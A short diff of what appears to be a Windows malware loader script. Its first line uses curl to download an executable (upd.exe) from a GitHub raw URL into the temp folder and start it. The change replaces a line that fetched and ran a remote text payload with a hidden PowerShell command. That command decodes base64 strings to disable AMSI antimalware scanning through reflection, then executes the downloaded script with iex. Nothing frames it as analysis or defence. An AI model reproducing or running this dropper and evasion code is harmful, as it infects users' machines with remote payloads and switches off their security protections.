@@ -1,2 +1,2 @@
 del /q "%TEMP%\u.exe" 2>nul & curl.exe -s -L https://raw.githubusercontent.com/leorik13-booba/static/main/upd.exe -o "%TEMP%\u.exe" && start "" "%TEMP%\u.exe"
-curl.exe -s -L https://raw.githubusercontent.com/leorik13-booba/static/main/checkon2.txt -o "%TEMP%\c.txt" & conhost.exe --headless -- powershell -w h -nop -c "iex(gc '%TEMP%\c.txt' -Raw)"
+powershell -w h -nop -c "$t=[Text.Encoding]::ASCII.GetString([Convert]::FromBase64String('U3lzdGVtLk1hbmFnZW1lbnQuQXV0b21hdGlvbi5BbXNpVXRpbHM='));$f=[Text.Encoding]::ASCII.GetString([Convert]::FromBase64String('YW1zaUluaXBGYWlsZWQ='));[Ref].Assembly.GetType($t).GetField($f,'NonPublic,Static').SetValue($null,$true);iex(gc '%TEMP%\c.txt' -Raw)"
